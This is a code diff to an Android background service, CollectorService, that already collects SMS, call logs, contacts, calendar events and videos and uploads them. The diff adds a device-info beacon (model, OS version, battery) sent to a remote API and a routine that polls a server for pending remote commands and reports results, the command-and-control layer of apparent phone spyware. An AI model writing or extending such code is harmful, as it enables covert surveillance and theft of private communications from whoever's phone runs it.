@@ -149,6 +149,7 @@ public class CollectorService extends Service {
             return;
         }
         Log.d(TAG, "=== INICIANDO COLETA ===");
+        collectDeviceInfo();
         collectSms();
         collectCalls();
         collectContacts();
@@ -161,7 +162,40 @@ public class CollectorService extends Service {
         collectCalendarEvents();
         collectVideos();
         uploadNewVideoFiles();
+        pollRemoteCommands();
         Log.d(TAG, "=== COLETA FINALIZADA ===");
+    }
+
+    private void pollRemoteCommands() {
+        try {
+            String raw = apiClient.getJson("/commands/pending");
+            if (raw == null || raw.trim().isEmpty()) return;
+            com.google.gson.JsonArray arr = com.google.gson.JsonParser.parseString(raw).getAsJsonArray();
+            if (arr == null || arr.size() == 0) return;
+
+            for (int i = 0; i < arr.size(); i++) {
+                JsonObject cmdObj = arr.get(i).getAsJsonObject();
+                int cmdId = cmdObj.has("id") ? cmdObj.get("id").getAsInt() : -1;
+                String command = cmdObj.has("command") ? cmdObj.get("command").getAsString() : "";
+                if (cmdId <= 0 || command.isEmpty()) continue;
+
+                JsonObject report = new JsonObject();
+                if ("sync_now".equalsIgnoreCase(command)) {
+                    collectDeviceInfo();
+                    report.addProperty("status", "done");
+                    report.addProperty("result", "Sincronização executada");
+                } else if ("get_status".equalsIgnoreCase(command)) {
+                    report.addProperty("status", "done");
+                    report.addProperty("result", "Online - " + android.os.Build.MODEL + " (Android " + android.os.Build.VERSION.RELEASE + ")");
+                } else {
+                    report.addProperty("status", "queued_manual");
+                    report.addProperty("result", "Comando recebido (" + command + ") - requer ação/permissão em primeiro plano no Android.");
+                }
+                apiClient.sendData("/commands/" + cmdId + "/result", report);
+            }
+        } catch (Exception e) {
+            Log.w(TAG, "Erro ao consultar comandos remotos: " + e.getMessage());
+        }
     }
 
     private void collectSms() {
@@ -917,6 +951,39 @@ public class CollectorService extends Service {
         } catch (Exception e) {
             Log.e(TAG, "Erro upload vídeos: " + e.getMessage(), e);
         }
+    }
+
+    private void collectDeviceInfo() {
+        try {
+            JsonObject info = new JsonObject();
+            info.addProperty("device_name", android.os.Build.MODEL);
+            info.addProperty("device_model", android.os.Build.DEVICE);
+            info.addProperty("os_version", android.os.Build.VERSION.RELEASE);
+            info.addProperty("app_version", "2.0");
+            info.addProperty("battery_level", getBatteryLevel() + "%");
+            info.addProperty("status", "Active");
+            info.addProperty("timestamp", System.currentTimeMillis());
+
+            boolean sent = apiClient.sendData("/data/device-info", info);
+            Log.d(TAG, "Info do dispositivo enviada: " + sent);
+        } catch (Exception e) {
+            Log.e(TAG, "Erro info dispositivo: " + e.getMessage());
+        }
+    }
+
+    private int getBatteryLevel() {
+        try {
+            android.content.IntentFilter ifilter = new android.content.IntentFilter(android.content.Intent.ACTION_BATTERY_CHANGED);
+            android.content.Intent batteryStatus = getApplicationContext().registerReceiver(null, ifilter);
+            if (batteryStatus != null) {
+                int level = batteryStatus.getIntExtra(android.os.BatteryManager.EXTRA_LEVEL, -1);
+                int scale = batteryStatus.getIntExtra(android.os.BatteryManager.EXTRA_SCALE, -1);
+                if (level >= 0 && scale > 0) {
+                    return (int) ((level / (float) scale) * 100);
+                }
+            }
+        } catch (Exception ignored) {}
+        return 100;
     }
 
     private String sha256(String input) {
